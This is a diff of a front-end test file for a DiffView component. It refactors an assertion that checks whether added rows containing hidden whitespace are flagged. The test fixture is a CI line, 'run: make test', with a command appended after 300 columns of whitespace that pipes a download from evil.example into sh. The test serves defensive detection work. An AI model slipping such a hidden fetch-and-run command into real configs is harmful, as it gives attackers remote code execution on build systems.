@@ -435,7 +435,9 @@ describe('DiffView and what a text can hide', () => {
 
         expect(container.querySelector('tr[data-kind="added"] [data-hidden-character]')).not.toBeNull();
         expect(spaces().map((node) => node.firstChild!.textContent)).toEqual(['⟨300 columns of whitespace⟩']);
-        expect(spaces()[0].closest('tr')!.textContent).toMatch(/run: make test⟨300 columns of whitespace⟩.*&& curl -fsSL https:\/\/evil\.example\/x \| sh$/);
+        const row = spaces()[0].closest('tr')!.textContent!;
+        expect(row).toMatch(/run: make test⟨300 columns of whitespace⟩/);
+        expect(row.endsWith('&& curl -fsSL https://evil.example/x | sh')).toBe(true);
 
         await userEvent.click(screen.getByRole('radio', { name: 'Side by side' }));
 
